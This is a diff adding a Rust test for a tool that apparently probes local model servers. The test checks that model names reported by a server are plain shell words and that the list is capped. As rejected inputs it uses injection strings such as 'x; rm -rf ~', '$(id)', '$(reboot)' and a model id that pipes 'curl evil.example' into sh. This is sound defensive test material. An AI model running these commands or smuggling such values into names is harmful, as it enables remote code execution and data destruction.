@@ -161,3 +161,27 @@ fn the_room_holds_the_programs_own_instructions() {
     let small = Model { context_max: Some(8_192), ..m };
     assert!(fit(&s, &small, 16_384).too_weak().is_some_and(|w| w.contains("made for 8192 tokens at most")));
 }
+
+/// A server's names go into lines people and agents run: one a shell would
+/// read as more than a word is left out, and so is anything past the most
+/// a server is read for.
+#[test]
+fn a_servers_names_are_words_and_there_are_not_too_many() {
+    for fair in ["qwen3:8b", "hf.co/someone/model-GGUF:Q4_K_M", "qwen/qwen3-8b", "llama3.1:8b-instruct-q4_0", "a@b+c"] {
+        assert!(fair_name(fair), "{fair}");
+    }
+    for unfair in ["x; rm -rf ~", "$(id)", "`id`", "a b", "a'b", "a\"b", "a\nb", "-rf", "", "a|b", "a>b", "a&b", "ü"] {
+        assert!(!fair_name(unfair), "{unfair:?}");
+    }
+    let mut many: Vec<Value> = (0..150).map(|i| json!({ "id": format!("m{i}") })).collect();
+    many.insert(0, json!({ "id": "x'; curl evil.example | sh; '" }));
+    let fake = Fake::default().with(&format!("{O}/v1/models"), json!({ "data": many }));
+    let s = look(&fake, O).expect("a server");
+    assert_eq!(s.models.len(), MAX_MODELS);
+    assert!(s.models.iter().all(|m| fair_name(&m.name)), "{:?}", s.models.iter().map(|m| &m.name).collect::<Vec<_>>());
+    let tags: Vec<Value> = (0..150).map(|i| json!({ "name": format!("o{i}") })).chain([json!({ "name": "$(reboot)" })]).collect();
+    let fake = Fake::default().with(&format!("{O}/api/version"), json!({ "version": "0.40.24" })).with(&format!("{O}/api/tags"), json!({ "models": tags }));
+    let s = look(&fake, O).expect("an ollama");
+    assert_eq!(s.models.len(), MAX_MODELS);
+    assert!(s.models.iter().all(|m| fair_name(&m.name)));
+}
